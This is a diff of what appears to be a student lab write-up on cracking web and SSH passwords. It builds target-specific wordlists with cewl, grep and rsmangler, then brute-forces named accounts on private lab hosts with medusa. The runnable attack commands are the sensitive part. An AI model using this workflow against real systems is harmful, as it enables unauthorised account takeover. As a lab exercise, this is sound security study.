@@ -23,7 +23,7 @@ rsmangler --file joe-new-passwords.txt -x 12 -m 9 --perms --double --reverse --s
 ```
 Then I ran medusa to try crack the password with the command 
 ```
-medusa 
+medusa -h 10.0.5.20 -u jeastman -P joe-mangled-passwords.txt -M http
 ```
 
 ![joe-password-correct](https://user-images.githubusercontent.com/61421800/135651892-776f5ceb-83f5-448c-8bcc-05994d31001a.PNG)
@@ -32,26 +32,91 @@ Medusa found the password for jeastman, and I was able to successfully log into 
 
 Then I tried cracking  joe eastman's ssh with the following commands
 ```
-sudo medusa -h 10.0.5.20 -u joe.eastman -P joe-mangled-passwords.txt -M ssh 
+medusa -h 10.0.5.20 -u joe.eastman -P joe-mangled-passwords.txt -M ssh 
 ```
 
-Next moved onto Duane Dunston
-First created a word list with cewl
-![duane-cewl](https://user-images.githubusercontent.com/61421800/135653329-27ea7c0c-751a-452c-94a8-aaf490662d7c.PNG)
 
-Again I grepped for just proper nouns and then created a new file. 
+### getting into devin's account
 
-![duane-grep](https://user-images.githubusercontent.com/61421800/135654129-dc664ef7-a66a-4ea0-8f65-adca5128f7d4.PNG)
-
-Although there are still too many words so I manually cut out words. Below is final word list used 
-
-![duane-new-list-small](https://user-images.githubusercontent.com/61421800/135655400-566c5eb6-c8fa-4539-a230-827c58226158.PNG)
-
-Then I inputted my small word list into rsmangler
+First grab the text off the page
 ```
-rsmangler --file duane-new-passwords.txt -x 12 -m 9 --perms --double --reverse --swap > duane-mangled-passwords.txt
+cewl -w devin-passwords-long.txt -d 1 -v http://10.0.5.21/bios/devin  
 ```
-![duane-mangle](https://user-images.githubusercontent.com/61421800/135655981-4f29d728-24ab-4c0d-af5c-96366681bd3b.PNG)
+
+```
+cat devin-passwords-long.txt | grep -o '\<[A-Z][a-z]*\>' > devin-new-passwords.txt   
+```
+
+![nano-devin-new-passwords](https://user-images.githubusercontent.com/61421800/135736025-b00a1a57-387a-4d57-ba36-2f6c9e3e7f16.PNG)
+
+
+The file had too many possible passwords so then it was broken into two files
+
+![devin-possible-passwords](https://user-images.githubusercontent.com/61421800/135736274-e0f853b2-d661-4cba-accd-40571d918de2.PNG)
+
+Then the files were both mangled 
+```
+rsmangler --file devin-new-passwords.txt -x 12 -m 9 --perms --double --reverse --swap > devin-mangled-passwords.txt  
+```
+
+![devin-passwords-rsmangler](https://user-images.githubusercontent.com/61421800/135736180-a8e86df1-b8ad-4f03-9cfa-d181b09afc53.PNG)
+```
+medusa -h 10.0.5.20 -u dpaden -P devin-mangled-passwords1.txt -M http    
+medusa -h 10.0.5.20 -u dpaden -P devin-mangled-passwords2.txt -M http    
+```
+Finally medusa was used to try get into devin's account. The first passwords didn't work, but the second batch did find the password
+
+![devin-password-success](https://user-images.githubusercontent.com/61421800/135736221-2e46038e-513d-4ebb-b574-c82748440b95.PNG)
+
+The account was also used to login to the web interface as well
+ 
+![devin-correct](https://user-images.githubusercontent.com/61421800/135736288-3a4e6d80-af2b-4190-9b41-433b528a6501.PNG)
+
+### getting into adam's account 
+
+Again the file was downloaded and then parsed
+```
+cewl -w adam-passwords-long.txt -d 1 -v http://10.0.5.21/bios/adam
+cat adam-passwords-long.txt | grep -o '\<[A-Z][a-z]*\>' > adam-passwords.txt
+```
+The adam password list was trimmed further manually to remove several words and the final file looked like the following
+
+![adam-nano](https://user-images.githubusercontent.com/61421800/135735392-13308912-5f70-4ea2-b5d3-a2617c99dd86.PNG)
+
+Next the passwords were mangled and 
+```
+rsmangler --file adam-passwords.txt -x 12 -m 9 --perms --double --reverse --swap > adam-mangled-passwords.txt 
+medusa -h 10.0.5.20 -u agoldstien -P adam-mangled-passwords.txt -M http 
+```
+
+![adam-success-http](https://user-images.githubusercontent.com/61421800/135735107-14d29505-fd18-4864-bc30-058528aee740.PNG)
+
+
+## Cracking SSH
+
+### Devin ssh cracking
+
+![devin-ssh-nano](https://user-images.githubusercontent.com/61421800/135737871-86f9fc96-7a69-4c72-8b20-1a37b2aaefbf.PNG)
+
+the passwords were then mangled
+```
+rsmangler --file devin-ssh-passwords.txt -x 12 -m 9 --perms --double --reverse --swap > devin-ssh-mangled-passwords.txt
+```
+
+then medusa was used to try crack the ssh password
+```
+medusa -h 10.0.5.20 -u devin.paden -P devin-ssh-mangled-passwords.txt -M ssh   
+```
+![devin-ssh-nano-and-rsmangler](https://user-images.githubusercontent.com/61421800/135738265-75af12b9-d3e7-40eb-b7a7-089d72f7a053.PNG)
+![devin-ssh-success](https://user-images.githubusercontent.com/61421800/135738422-8e0c6b93-d8c9-4b56-94c2-8e87877a2b59.PNG)
+
+
+
+### joe ssh cracking
+
+
+![joe-ssh-cat-rsmangler](https://user-images.githubusercontent.com/61421800/135738867-59467c21-5f99-4890-a70c-627e14b5728f.PNG)
+
 
 ## Reflection
 
